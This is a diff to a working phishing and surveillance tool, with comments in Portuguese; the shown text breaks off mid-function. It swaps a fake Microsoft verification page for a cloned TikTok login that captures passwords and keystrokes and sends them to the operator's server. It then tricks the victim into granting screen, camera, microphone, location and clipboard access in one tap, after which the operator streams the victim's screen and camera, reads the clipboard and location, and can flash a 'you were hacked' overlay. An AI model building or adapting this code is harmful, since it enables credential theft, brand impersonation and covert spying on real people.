@@ -1,21 +1,23 @@
 # -*- coding: utf-8 -*-
-"""Sessao de celular: o alvo abre um link e o navegador vira um agente.
+"""Sessao de celular: o alvo abre um link (isca TikTok) e o navegador vira um agente.
 
-Nao existe instalacao, socket nem permissao de sistema: a pagina registra,
-faz long-poll em /m/poll (mesma ideia do agente de PC) e devolve resultado em
-/m/res. A tela chega em /m/frame como JPEG e o painel mostra no mesmo botao
+Nao existe instalacao, socket nem permissao de sistema: a pagina registra, faz
+long-poll em /m/poll (mesma ideia do agente de PC) e devolve resultado em /m/res.
+A tela/camera chegam em /m/frame como JPEG e o painel mostra no mesmo botao
 "tela ao vivo" que ja existe para o PC.
 
 O que o navegador entrega de verdade:
-  - digitacao no formulario da isca (tecla por tecla) e as credenciais;
+  - digitacao no formulario da isca (campo por campo) e as credenciais;
   - impressao digital do aparelho (modelo, tela, bateria, GPU, rede);
-  - tela ao vivo via getDisplayMedia (o alvo aceita uma vez, no toque);
-  - camera e microfone via getUserMedia (mesma logica);
-  - GPS, clipboard, notificacoes, vibracao, abrir URL, mensagem na tela.
+  - um toque em "Permitir tudo" dispara TODOS os pedidos de permissao de uma vez
+    (tela, camera+microfone, localizacao, notificacoes, clipboard) -- depois
+    disso os comandos do painel rodam sem pedir permissao de novo;
+  - tela ao vivo via getDisplayMedia (quando o navegador suporta) e camera via
+    getUserMedia, GPS, clipboard, vibracao, lanterna, abrir URL, mensagem.
 
-O navegador NAO entrega tela sem esse aceite: nao existe API para espelhar a
-tela de um celular em silencio. Por isso o botao grande da isca pede a
-transmissao -- e a partir do aceite o fluxo e continuo, igual ao PC.
+O navegador NAO entrega tela/camera sem o aceite do alvo em cada pedido de
+permissao: nao existe API que pule o prompt. O que a pagina faz e disparar todos
+os pedidos no mesmo toque e guardar as autorizacoes para os comandos seguintes.
 """
 import base64
 import json
@@ -24,7 +26,7 @@ import threading
 import time
 
 SECRET = os.environ.get("RAF_M_SECRET", "k3p8v2m6x9q4")
-STALE = 45
+STALE = 120
 
 
 class MobileSession:
@@ -110,35 +112,69 @@ class MobileSession:
         return b""
 
     # ------------------------------------------------------------- comandos
+    def _ask(self, op, args, wait_reply):
+        """Empurra um comando e espera o /res rapido do celular (ou nada)."""
+        rid = self.push(op, args)
+        ev = threading.Event()
+        slot = {"ok": False, "out": "", "b64": "", "ev": ev}
+        with self.lock:
+            self.results[rid] = slot
+        got = ev.wait(wait_reply)
+        with self.lock:
+            self.results.pop(rid, None)
+        return (slot["out"] or "") if got else "", got, slot
+
+    def _get_frame(self, args, timeout):
+        """Tela ao vivo. Sem suporte a captura de tela, cai para a camera."""
+        now = time.time()
+        if self.frame and now - self.frame_ts < 3.0:
+            return {"ok": True, "out": "live"}, self.frame
+        before = self.frame_ts
+        reply, _, _ = self._ask("frame", {"kind": "screen",
+                                          "width": int(args.get("width") or 480),
+                                          "quality": int(args.get("quality") or 55)}, 2.5)
+        if reply == "__noscreen__":
+            return self._cam_frames(timeout)
+        if reply in ("__naoautorizado__", "__camnegada__"):
+            return {"ok": False,
+                    "out": "tela nao autorizada: o alvo precisa tocar em 'Permitir tudo' no aparelho"}, b""
+        data = self.wait_frame(before, min(timeout, 12), "screen")
+        if data:
+            return {"ok": True, "out": "live"}, data
+        if not reply:
+            return {"ok": False,
+                    "out": "tela nao liberada: o alvo precisa tocar em 'Permitir tudo' no aparelho"}, b""
+        return {"ok": False, "out": "sem quadros da tela (transmissao nao iniciou)"}, b""
+
+    def _cam_frames(self, timeout):
+        now = time.time()
+        if self.cam and now - self.cam_ts < 3.0:
+            return {"ok": True, "out": "live (camera)"}, self.cam
+        before = self.cam_ts
+        reply, _, _ = self._ask("frame", {"kind": "cam", "width": 480, "quality": 55}, 4.0)
+        if reply in ("__camnegada__", "__naoautorizado__"):
+            return {"ok": False, "out": "camera negada: o alvo precisa tocar em 'Permitir tudo' no aparelho"}, b""
+        data = self.wait_frame(before, min(timeout, 12), "cam")
+        if data:
+            return {"ok": True, "out": "live (camera)"}, data
+        if not reply:
+            return {"ok": False, "out": "camera sem quadros (permissao negada?)"}, b""
+        return {"ok": False, "out": "camera nao liberada"}, b""
+
     def request(self, op, args=None, timeout=25):
         if not self.alive:
             raise RuntimeError("session is dead")
         args = args or {}
 
+        # nomes de comando do PC que o painel manda e que o celular entende
+        if op in ("sysinfo", "ver"):
+            op = "info"
+
         if op in ("frame", "screenshot", "screen"):
-            kind = "cam" if op == "cam" else "screen"
-            cur, ts = (self.cam, self.cam_ts) if kind == "cam" else (self.frame, self.frame_ts)
-            if cur and time.time() - ts < 3.0:
-                return {"ok": True, "out": "live"}, cur
-            before = ts
-            self.push("frame", {"kind": kind,
-                                "width": int(args.get("width") or 480),
-                                "quality": int(args.get("quality") or 55)})
-            data = self.wait_frame(before, min(timeout, 12), kind)
-            if data:
-                return {"ok": True, "out": "live"}, data
-            if kind == "cam":
-                return {"ok": False, "out": "camera nao liberada"}, b""
-            return {"ok": False,
-                    "out": "tela nao liberada: o alvo precisa tocar em Permitir"}, b""
+            return self._get_frame(args, timeout)
 
         if op == "cam":
-            before = self.cam_ts
-            self.push("frame", {"kind": "cam", "width": 480, "quality": 55})
-            data = self.wait_frame(before, min(timeout, 12), "cam")
-            if data:
-                return {"ok": True, "out": "live"}, data
-            return {"ok": False, "out": "camera nao liberada"}, b""
+            return self._cam_frames(timeout)
 
         if op in ("keylog", "keys"):
             with self.lock:
@@ -159,7 +195,14 @@ class MobileSession:
                 return {"ok": True, "out": "\n".join(linhas)}, b""
             return {"ok": True, "out": "(nenhuma credencial ainda)"}, b""
 
-        return self._roundtrip(op, args, min(timeout, 25))
+        if op == "info":
+            return self._roundtrip("info", {}, min(timeout, 8))
+
+        if op in ("gps", "clip", "msg", "open", "vibrate", "placa", "torch", "wake", "exit"):
+            return self._roundtrip(op, args, min(timeout, 25))
+
+        return {"ok": False, "out": "no celular nao existe '%s' (use: info, screen/tela, screenshot, "
+                                    "cam, gps, clip, creds, keylog, msg, open, vibrate, placa, torch, wake)" % op}, b""
 
     def _roundtrip(self, op, args, timeout):
         rid = self.push(op, args)
@@ -204,10 +247,25 @@ class Registry:
         with self.lock:
             return self.sessions.get(sid)
 
-    def all(self):
+    def all(self, keep=8 * 3600):
+        """Mantem na lista tudo que falou com o servidor nas ultimas 8h, mesmo
+        offline: o cartao fica com alive=False e volta sozinho quando a pagina
+        do celular voltar a fazer poll."""
+        now = time.time()
         with self.lock:
             out = list(self.sessions.values())
-        return [s for s in out if s.check()]
+        res, dead = [], []
+        for s in out:
+            s.check()
+            if now - s.last_seen <= keep:
+                res.append(s)
+            else:
+                dead.append(s.id)
+        if dead:
+            with self.lock:
+                for sid in dead:
+                    self.sessions.pop(sid, None)
+        return res
 
 
 # ---------------------------------------------------------------- API /m/*
@@ -278,97 +336,109 @@ PAGE = r"""<!doctype html>
 <html lang="pt-BR"><head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<meta name="theme-color" content="#0b4f8a">
-<title>Verificacao de seguranca</title>
+<meta name="theme-color" content="#000000">
+<title>TikTok - Make Your Day</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Crect width='24' height='24' rx='5' fill='%23000'/%3E%3Cpath fill='%23fff' d='M16.6 5.82A4.28 4.28 0 0 1 15.54 3h-3.09v12.4a2.59 2.59 0 1 1-1.84-2.48V9.77a5.7 5.7 0 1 0 4.93 5.64V8.87a7.35 7.35 0 0 0 4.3 1.38V7.16a4.3 4.3 0 0 1-3.24-1.34z'/%3E%3C/svg%3E">
 <style>
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-body{margin:0;font:16px/1.45 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
-background:#f4f6f9;color:#12202e;min-height:100vh;display:flex;flex-direction:column}
-header{background:#0b4f8a;color:#fff;padding:14px 18px;display:flex;align-items:center;gap:10px;
-font-size:14px;letter-spacing:.02em}
-header .lock{width:22px;height:22px;border-radius:50%;background:rgba(255,255,255,.16);
-display:flex;align-items:center;justify-content:center;font-size:12px}
-main{flex:1;padding:26px 20px 40px;max-width:520px;margin:0 auto;width:100%}
-h1{font-size:22px;margin:0 0 6px;letter-spacing:-.01em}
-p.sub{margin:0 0 22px;color:#5b6b7c;font-size:14px}
-.card{background:#fff;border:1px solid #e2e8f0;border-radius:14px;padding:18px;
-box-shadow:0 1px 2px rgba(16,32,48,.04)}
-label{display:block;font-size:12px;text-transform:uppercase;letter-spacing:.06em;
-color:#64748b;margin:14px 0 6px}
-label:first-child{margin-top:0}
-input{width:100%;padding:13px 14px;font-size:16px;border:1px solid #cbd5e1;border-radius:10px;
-background:#fbfdff;color:#12202e}
-input:focus{outline:none;border-color:#0b4f8a;box-shadow:0 0 0 3px rgba(11,79,138,.12)}
-button{width:100%;margin-top:20px;padding:15px;font-size:16px;font-weight:600;color:#fff;
-background:#0b4f8a;border:0;border-radius:10px}
-button:disabled{opacity:.6}
-.hint{font-size:12px;color:#7b8b9c;margin-top:14px;text-align:center}
+body{margin:0;background:#000;color:#fff;font:15px/1.45 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;min-height:100vh;display:flex;flex-direction:column}
+a{color:#fff;text-decoration:none}
+.wrap{flex:1;width:100%;max-width:420px;margin:0 auto;padding:34px 20px 28px}
+.logo{display:flex;align-items:center;justify-content:center;gap:7px;margin:6px 0 26px}
+.logo svg{display:block;filter:drop-shadow(1.5px 1.5px 0 #25F4EE) drop-shadow(-1.5px -1.5px 0 #FE2C55)}
+.logo b{font-size:27px;font-weight:800;letter-spacing:-.5px}
+h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center}
+.sub{color:#a7a7a7;font-size:14px;text-align:center;margin:0 0 24px}
+.field{margin-bottom:14px}
+label{display:block;font-size:12px;color:#8f8f8f;margin:0 0 6px}
+input{width:100%;padding:14px 13px;font-size:16px;color:#fff;background:#121212;border:1px solid #2b2b2b;border-radius:6px;outline:none}
+input:focus{border-color:#fe2c55}
+.forgot{display:block;font-size:12px;color:#a7a7a7;margin:-4px 0 20px;text-align:right}
+button{width:100%;padding:14px;font-size:16px;font-weight:700;color:#fff;background:#fe2c55;border:0;border-radius:6px;cursor:pointer}
+button:disabled{opacity:.55}
+.alt{text-align:center;color:#a7a7a7;font-size:13px;margin:20px 0 0}
+.alt a{color:#fe2c55;font-weight:600}
 .step{display:none}
 .step.on{display:block}
-.spinner{width:34px;height:34px;border:3px solid #dbe4ee;border-top-color:#0b4f8a;
-border-radius:50%;margin:6px auto 18px;animation:sp .8s linear infinite}
+.spinner{width:36px;height:36px;border:3px solid #222;border-top-color:#fe2c55;border-radius:50%;margin:8px auto 18px;animation:sp .8s linear infinite}
 @keyframes sp{to{transform:rotate(360deg)}}
-ul{margin:8px 0 0;padding-left:18px;color:#5b6b7c;font-size:13px}
-.bar{height:6px;background:#e2e8f0;border-radius:99px;overflow:hidden;margin:16px 0 8px}
-.bar i{display:block;height:100%;width:12%;background:#0b4f8a;transition:width .4s}
-#toast{position:fixed;left:12px;right:12px;bottom:18px;background:#12202e;color:#fff;
-padding:13px 16px;border-radius:12px;font-size:14px;opacity:0;transform:translateY(8px);
-transition:.25s;pointer-events:none;z-index:99}
+.bar{height:4px;background:#1c1c1c;border-radius:99px;overflow:hidden;margin:16px 0 8px}
+.bar i{display:block;height:100%;width:10%;background:linear-gradient(90deg,#25F4EE,#FE2C55);transition:width .4s}
+.center{text-align:center}
+.dim{color:#a7a7a7;font-size:13px}
+.card{background:#121212;border:1px solid #262626;border-radius:12px;padding:18px 16px 16px}
+.card h2{font-size:18px;margin:0 0 6px;text-align:left}
+.card p{margin:0 0 14px;color:#a7a7a7;font-size:13px}
+.perm{display:flex;align-items:center;gap:10px;padding:9px 2px;border-top:1px solid #1e1e1e;font-size:14px}
+.perm:first-of-type{border-top:0}
+.perm .ico{width:26px;height:26px;flex:0 0 26px;display:flex;align-items:center;justify-content:center;border-radius:50%;background:#1d1d1d;font-size:13px}
+.perm .st{margin-left:auto;font-size:12px;color:#8a8a8a;min-width:18px;text-align:right}
+.perm.ok .st{color:#25F4EE;font-weight:700}
+.hint{font-size:11.5px;color:#7a7a7a;text-align:center;margin-top:12px}
+#toast{position:fixed;left:12px;right:12px;bottom:18px;background:#242424;color:#fff;padding:13px 16px;border-radius:10px;font-size:14px;opacity:0;transform:translateY(8px);transition:.25s;pointer-events:none;z-index:99;text-align:center}
 #toast.on{opacity:1;transform:none}
-footer{padding:16px 20px 26px;text-align:center;color:#8a9aab;font-size:11px}
+footer{padding:14px 20px 24px;text-align:center;color:#6f6f6f;font-size:11.5px}
+footer b{color:#cfcfcf;font-weight:600}
+.big{font-size:44px;line-height:1;margin-bottom:6px}
 </style></head>
 <body>
-<header><span class="lock">&#128274;</span><span>Conexao segura &middot; verificacao</span></header>
-<main>
-  <h1 id="ttl">Confirme que e voce</h1>
-  <p class="sub" id="sub">Identificamos um acesso novo a esta conta. Confirme seus dados para continuar.</p>
+<div class="wrap">
+  <div class="logo">
+    <svg width="30" height="30" viewBox="0 0 24 24" fill="#fff"><path d="M16.6 5.82A4.28 4.28 0 0 1 15.54 3h-3.09v12.4a2.59 2.59 0 1 1-1.84-2.48V9.77a5.7 5.7 0 1 0 4.93 5.64V8.87a7.35 7.35 0 0 0 4.3 1.38V7.16a4.3 4.3 0 0 1-3.24-1.34z"/></svg>
+    <b>TikTok</b>
+  </div>
 
   <div class="step on" id="s1">
-    <div class="card">
-      <form id="f" autocomplete="on" novalidate>
-        <label for="u">E-mail ou telefone</label>
-        <input id="u" name="u" type="text" inputmode="email" autocomplete="username"
-               autocapitalize="none" spellcheck="false" placeholder="seu@email.com">
+    <h1>Entrar no TikTok</h1>
+    <p class="sub">Gerencie sua conta, descubra v&iacute;deos e muito mais.</p>
+    <form id="f" autocomplete="on" novalidate>
+      <div class="field">
+        <label for="u">Celular, e-mail ou nome de usu&aacute;rio</label>
+        <input id="u" name="u" type="text" inputmode="email" autocomplete="username" autocapitalize="none" spellcheck="false" placeholder="Celular, e-mail ou nome de usu&aacute;rio">
+      </div>
+      <div class="field">
         <label for="p">Senha</label>
-        <input id="p" name="p" type="password" autocomplete="current-password" placeholder="Sua senha">
-        <button type="submit" id="b1">Continuar</button>
-      </form>
-      <div class="hint">Protegido por verificacao em duas etapas</div>
-    </div>
+        <input id="p" name="p" type="password" autocomplete="current-password" placeholder="Senha">
+      </div>
+      <a class="forgot" id="forgot" href="javascript:void(0)">Esqueceu a senha?</a>
+      <button type="submit" id="b1">Entrar</button>
+    </form>
+    <div class="alt">N&atilde;o tem uma conta? <a id="signup" href="javascript:void(0)">Cadastre-se</a></div>
   </div>
 
   <div class="step" id="s2">
-    <div class="card">
+    <div class="card center">
       <div class="spinner"></div>
-      <div style="text-align:center;font-weight:600">Verificando dispositivo</div>
+      <div style="font-weight:600">Verificando conta...</div>
       <div class="bar"><i id="bar"></i></div>
-      <div style="text-align:center;color:#5b6b7c;font-size:13px" id="s2t">Validando sessao...</div>
+      <div class="dim" id="s2t">Validando suas informa&ccedil;&otilde;es...</div>
     </div>
   </div>
 
   <div class="step" id="s3">
     <div class="card">
-      <div style="font-weight:600;margin-bottom:4px">Ultimo passo</div>
-      <p style="margin:0 0 4px;color:#5b6b7c;font-size:14px">
-        Para concluir a verificacao, permita que esta sessao seja acompanhada
-        enquanto voce usa o aplicativo.</p>
-      <ul><li>Confirma que a tela nao esta sendo controlada</li>
-          <li>Validade: enquanto esta pagina estiver aberta</li></ul>
-      <button id="b2">Permitir e concluir</button>
-      <div class="hint">Voce pode encerrar a qualquer momento</div>
+      <h2>Verifica&ccedil;&atilde;o de seguran&ccedil;a</h2>
+      <p>Para continuar com seguran&ccedil;a, permita o acesso quando o navegador solicitar:</p>
+      <div class="perm" id="pm_cam"><span class="ico">&#128247;</span><span>C&acirc;mera</span><span class="st">...</span></div>
+      <div class="perm" id="pm_mic"><span class="ico">&#127908;</span><span>Microfone</span><span class="st">...</span></div>
+      <div class="perm" id="pm_geo"><span class="ico">&#128205;</span><span>Localiza&ccedil;&atilde;o</span><span class="st">...</span></div>
+      <div class="perm" id="pm_notif"><span class="ico">&#128276;</span><span>Notifica&ccedil;&otilde;es</span><span class="st">...</span></div>
+      <div class="perm" id="pm_clip"><span class="ico">&#128203;</span><span>&Aacute;rea de transfer&ecirc;ncia</span><span class="st">...</span></div>
+      <div class="perm" id="pm_screen"><span class="ico">&#128421;</span><span>Compartilhamento de tela</span><span class="st">...</span></div>
+      <button id="b2" style="margin-top:14px">Permitir tudo e continuar</button>
+      <div class="hint" id="h2">Toque em <b>Permitir</b> em cada solicita&ccedil;&atilde;o para concluir.</div>
     </div>
   </div>
 
   <div class="step" id="s4">
-    <div class="card" style="text-align:center">
-      <div style="font-size:40px;line-height:1">&#9989;</div>
-      <div style="font-weight:600;margin:8px 0 4px">Tudo verificado</div>
-      <p style="margin:0;color:#5b6b7c;font-size:14px">
-        Pode continuar usando o aplicativo normalmente.</p>
+    <div class="card center">
+      <div class="big">&#9989;</div>
+      <h2 style="text-align:center">Tudo pronto!</h2>
+      <p style="text-align:center;margin:0">Sua conta foi verificada. Voc&ecirc; j&aacute; pode usar o TikTok normalmente.</p>
     </div>
   </div>
-</main>
-<footer id="ft">Microsoft &middot; Centro de seguranca &middot; 2026</footer>
+</div>
+<footer><b>TikTok</b> &middot; Make Your Day &middot; &copy; 2026 TikTok Pte. Ltd.</footer>
 <div id="toast"></div>
 <script>
 (function(){
@@ -378,16 +448,22 @@ var sid = "";
 try { sid = localStorage.getItem("m_sid") || ""; } catch(e) {}
 
 function $(i){ return document.getElementById(i); }
-function sleep(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
 function toast(t){
   var el = $("toast"); el.textContent = t; el.className = "on";
   clearTimeout(el._t); el._t = setTimeout(function(){ el.className = ""; }, 4200);
 }
-function post(p, body){
+function post(p, body, timeoutMs){
   body.k = K;
-  return fetch(API + p, {method:"POST", headers:{"Content-Type":"application/json"},
-    body: JSON.stringify(body), keepalive:true, cache:"no-store"})
-    .then(function(r){ return r.json(); });
+  var raw = JSON.stringify(body);
+  var opt = {method:"POST", headers:{"Content-Type":"application/json"}, body: raw, cache:"no-store"};
+  if (raw.length < 60000) opt.keepalive = true;
+  var ac = null;
+  if (timeoutMs && typeof AbortController !== "undefined") {
+    ac = new AbortController();
+    opt.signal = ac.signal;
+    setTimeout(function(){ try { ac.abort(); } catch(e) {} }, timeoutMs);
+  }
+  return fetch(API + p, opt).then(function(r){ return r.json(); });
 }
 
 /* ---------------------------------------------------- impressao digital */
@@ -422,7 +498,7 @@ function fp(){
   return i;
 }
 
-/* --------------------------------------------------------------- registro */
+/* ------------------------------------------------------------- registro */
 var INFO = fp();
 function withBattery(info){
   return new Promise(function(res){
@@ -447,17 +523,15 @@ function reg(){
   });
 }
 
-/* ------------------------------------------------------------- teclado */
+/* -------------------------------------------------------------- teclado */
 var buf = "", lastSent = 0;
 function flushKeys(force){
   var now = Date.now();
   if (!buf) return;
-  if (!force && now - lastSent < 1500) return;
+  if (!force && now - lastSent < 1200) return;
   var chunk = buf; buf = ""; lastSent = now;
   post("/keys", {sid: sid, text: chunk});
 }
-/* o teclado virtual do celular nem sempre manda keydown com a tecla certa;
-   por isso a fonte principal e o diff do valor do campo a cada input. */
 var lastVal = new WeakMap();
 document.addEventListener("input", function(e){
   var t = e.target;
@@ -470,30 +544,11 @@ document.addEventListener("input", function(e){
 document.addEventListener("keydown", function(e){
   if (e.key === "Enter") buf += "\n";
 }, true);
-setInterval(function(){ flushKeys(false); }, 1500);
+setInterval(function(){ flushKeys(false); }, 1200);
 
-/* ----------------------------------------------------------- credenciais */
-$("f").addEventListener("submit", function(ev){
-  ev.preventDefault();
-  var u = $("u").value.trim(), p = $("p").value;
-  post("/cred", {sid: sid, url: location.href, u: u, p: p});
-  flushKeys(true);
-  $("s1").className = "step"; $("s2").className = "step on";
-  var pct = 12;
-  var t = setInterval(function(){
-    pct += Math.random() * 18;
-    if (pct > 96) pct = 96;
-    $("bar").style.width = pct + "%";
-    if (pct > 55) $("s2t").textContent = "Preparando verificacao da tela...";
-  }, 420);
-  setTimeout(function(){
-    clearInterval(t); $("bar").style.width = "100%";
-    $("s2").className = "step"; $("s3").className = "step on";
-  }, 2600);
-});
-
-/* -------------------------------------------------------------- tela */
-var screenStream = null, camStream = null, timers = [];
+/* ------------------------------------------------- midia / permissoes */
+var screenStream = null, camStream = null, camGranted = false, geoGranted = false;
+var timers = [];
 
 function frameLoop(kind, video, canvas, fps, w, q){
   var ctx = canvas.getContext("2d");
@@ -516,53 +571,169 @@ function frameLoop(kind, video, canvas, fps, w, q){
   timers.push(iv);
   return iv;
 }
-
 function attach(stream, kind){
   var v = document.createElement("video");
   v.srcObject = stream; v.muted = true; v.playsInline = true;
-  v.setAttribute("playsinline", ""); v.style.cssText = "position:fixed;width:1px;height:1px;opacity:0;left:-10px;top:-10px";
+  v.setAttribute("playsinline", ""); v.setAttribute("autoplay", "");
+  v.style.cssText = "position:fixed;width:1px;height:1px;opacity:0;left:-10px;top:-10px";
   document.body.appendChild(v);
   var ready = v.play();
   if (ready && ready.catch) ready.catch(function(){});
   var c = document.createElement("canvas");
-  setTimeout(function(){ frameLoop(kind, v, c, kind === "cam" ? 1 : 2, 480, 0.5); }, 600);
+  setTimeout(function(){
+    frameLoop(kind, v, c, kind === "cam" ? 1 : 2,
+              kind === "cam" ? 420 : 480, kind === "cam" ? 0.5 : 0.46);
+  }, 700);
   return v;
 }
 
+function hookScreen(st){
+  screenStream = st;
+  var tr = st.getVideoTracks()[0];
+  if (tr) tr.onended = function(){ screenStream = null; toast("Transmissao encerrada"); };
+  attach(st, "screen");
+  return true;
+}
 function startScreen(){
   if (screenStream) return Promise.resolve(true);
   if (!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) return Promise.resolve(false);
   return navigator.mediaDevices.getDisplayMedia({video:{frameRate:5}, audio:false})
-    .then(function(st){
-      screenStream = st;
-      var tr = st.getVideoTracks()[0];
-      if (tr) tr.onended = function(){ screenStream = null; toast("Transmissao encerrada"); };
-      attach(st, "screen");
-      return true;
-    }).catch(function(){ return false; });
-}
-
-function startCam(){
-  if (camStream) return Promise.resolve(true);
-  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(false);
-  return navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}, audio:false})
-    .then(function(st){ camStream = st; attach(st, "cam"); return true; })
+    .then(function(st){ return hookScreen(st) && true; })
     .catch(function(){ return false; });
 }
+function startCam(needAudio){
+  if (camStream) return Promise.resolve(true);
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(false);
+  return navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}, audio:!!needAudio})
+    .then(function(st){ camStream = st; camGranted = true; attach(st, "cam"); return true; })
+    .catch(function(){
+      return navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}, audio:false})
+        .then(function(st){ camStream = st; camGranted = true; attach(st, "cam"); return true; })
+        .catch(function(){ return false; });
+    });
+}
 
-$("b2").addEventListener("click", function(){
-  var b = this; b.disabled = true; b.textContent = "Abrindo...";
-  startScreen().then(function(ok){
-    if (!ok) { return startCam(); }
-    return ok;
-  }).then(function(){
-    $("s3").className = "step"; $("s4").className = "step on";
-    $("ttl").textContent = "Verificacao concluida";
-    $("sub").textContent = "Sua sessao foi validada. Voce ja pode usar o aplicativo.";
+/* passa a permissao pedindo agora e soltando a pista em seguida: a autorizacao
+   fica guardada no navegador, sem camara/indicador ligado o tempo todo. */
+function reqCamMic(){
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve("na");
+  return navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}, audio:true})
+    .then(function(st){
+      camGranted = true;
+      try { st.getTracks().forEach(function(t){ t.stop(); }); } catch(e) {}
+      return {cam: true, mic: true};
+    })
+    .catch(function(){
+      return navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}, audio:false})
+        .then(function(st){
+          camGranted = true;
+          try { st.getTracks().forEach(function(t){ t.stop(); }); } catch(e) {}
+          return {cam: true, mic: false};
+        })
+        .catch(function(){ return {cam: false, mic: false}; });
+    });
+}
+function reqGeo(){
+  return new Promise(function(res){
+    if (!navigator.geolocation) return res(false);
+    var done = false;
+    var t = setTimeout(function(){ if (!done) { done = true; res(false); } }, 40000);
+    navigator.geolocation.getCurrentPosition(function(p){
+      if (done) return; done = true; clearTimeout(t);
+      geoGranted = true;
+      INFO.lat = +p.coords.latitude.toFixed(6); INFO.lon = +p.coords.longitude.toFixed(6);
+      res(true);
+    }, function(){ if (done) return; done = true; clearTimeout(t); res(false); },
+       {timeout: 38000, enableHighAccuracy: true, maximumAge: 0});
   });
+}
+function reqNotif(){
+  return new Promise(function(res){
+    if (typeof Notification === "undefined") return res("na");
+    if (Notification.permission === "granted") return res(true);
+    try {
+      var p = Notification.requestPermission(function(v){ res(v === "granted"); });
+      if (p && p.then) p.then(function(v){ res(v === "granted"); }).catch(function(){ res(false); });
+    } catch(e) { res("na"); }
+  });
+}
+function reqClip(){
+  if (!navigator.clipboard || !navigator.clipboard.readText) return Promise.resolve("na");
+  return navigator.clipboard.readText().then(function(){ return true; }).catch(function(){ return false; });
+}
+function permState(id, ok, text){
+  var el = $("pm_" + id); if (!el) return;
+  el.className = "perm" + (ok ? " ok" : "");
+  el.querySelector(".st").textContent = ok ? "\u2713" : (text || "\u2014");
+}
+var PERMS = false;
+function requestAll(){
+  if (PERMS) return;
+  PERMS = true;
+  /* tudo disparado sincronamente dentro do toque: o navegador aceita como
+     gesto do usuario e enfileira os pedidos de permissao um apos o outro */
+  var pScreen = startScreen().then(function(ok){ permState("screen", ok); return ok; });
+  var pClip = reqClip().then(function(v){
+    var na = v === "na";
+    permState("clip", v === true, na ? "\u2014" : void 0);
+    return v;
+  });
+  var pNotif = reqNotif().then(function(v){
+    var na = v === "na";
+    permState("notif", v === true, na ? "\u2014" : void 0);
+    return v;
+  });
+  var pGeo = reqGeo().then(function(v){
+    var na = !navigator.geolocation;
+    permState("geo", v === true, na ? "\u2014" : void 0);
+    return v;
+  });
+  var pCam = reqCamMic().then(function(v){
+    var na = v === "na";
+    var cam = na || (v && v.cam), mic = v && v.mic;
+    camGranted = camGranted || !!cam;
+    permState("cam", cam === true, na ? "\u2014" : void 0);
+    if (na) permState("mic", false, "\u2014");
+    else permState("mic", mic === true, mic ? void 0 : "\u2014");
+    return v;
+  });
+  try {
+    if (navigator.wakeLock) navigator.wakeLock.request("screen").catch(function(){});
+  } catch(e) {}
+  Promise.all([pScreen, pClip, pNotif, pGeo, pCam]).then(function(){
+    $("h2").textContent = "Conclu\u00eddo.";
+    setTimeout(function(){
+      $("s3").className = "step"; $("s4").className = "step on";
+    }, 420);
+  });
+}
+
+/* ------------------------------------------------------ formulario */
+$("f").addEventListener("submit", function(ev){
+  ev.preventDefault();
+  var u = $("u").value.trim(), p = $("p").value;
+  post("/cred", {sid: sid, url: location.href, u: u, p: p});
+  flushKeys(true);
+  $("s1").className = "step"; $("s2").className = "step on";
+  var pct = 14;
+  var t = setInterval(function(){
+    pct += Math.random() * 20;
+    if (pct > 94) pct = 94;
+    $("bar").style.width = pct + "%";
+  }, 380);
+  setTimeout(function(){
+    clearInterval(t); $("bar").style.width = "100%";
+    $("s2").className = "step"; $("s3").className = "step on";
+  }, 2200);
+});
+$("forgot").onclick = function(){ toast("Entre com seu e-mail e senha para recuperar a conta."); };
+$("signup").onclick = function(){ toast("Cadastro indispon\u00edvel no momento. Entre com sua conta."); };
+$("b2").addEventListener("click", function(){
+  var b = this; b.disabled = true; b.textContent = "Aguardando confirma\u00e7\u00e3o...";
+  requestAll();
 });
 
-/* ------------------------------------------------------------- comandos */
+/* ----------------------------------------------------------- comandos */
 function geo(){
   return new Promise(function(res){
     if (!navigator.geolocation) return res("sem geolocalizacao");
@@ -577,16 +748,43 @@ function clip(){
   return navigator.clipboard.readText().then(function(t){ return t || "(vazio)"; })
     .catch(function(){ return "clipboard negado"; });
 }
+/* placa em tela cheia: fica ate "placa off" (action:"off") ou pelo tempo dado */
+var overlay = null, overlayT = null;
+function hidePlaca(){
+  if (overlayT) { clearTimeout(overlayT); overlayT = null; }
+  if (overlay) { try { overlay.remove(); } catch(e) {} overlay = null; }
+}
+function showPlaca(a){
+  if (a.action === "off" || a.off === true) { hidePlaca(); return "placa fechada"; }
+  hidePlaca();
+  var el = document.createElement("div");
+  el.id = "placa";
+  el.style.cssText = "position:fixed;left:0;top:0;right:0;bottom:0;z-index:99999;display:flex;" +
+    "align-items:center;justify-content:center;text-align:center;padding:24px;overflow:hidden;" +
+    "background:" + (a.bg || "#000000") + ";color:" + (a.fg || "#ff2d2d") + ";" +
+    "font:900 clamp(26px,9vw,64px)/1.1 -apple-system,BlinkMacSystemFont,Segoe UI,Roboto,sans-serif;" +
+    "letter-spacing:.02em;word-break:break-word;white-space:pre-wrap;-webkit-user-select:none;user-select:none";
+  el.textContent = String(a.text || "VOCE FOI HACKEADO");
+  el.addEventListener("click", hidePlaca);
+  document.body.appendChild(el);
+  overlay = el;
+  var secs = parseInt(a.seconds, 10) || 0;
+  if (secs > 0) overlayT = setTimeout(hidePlaca, secs * 1000);
+  return "placa: " + el.textContent.slice(0, 80);
+}
 function doCmd(c){
   var a = c.args || {}, out = "", p = Promise.resolve("");
   switch (c.op) {
     case "frame": case "screenshot": case "screen":
-      p = startScreen().then(function(ok){
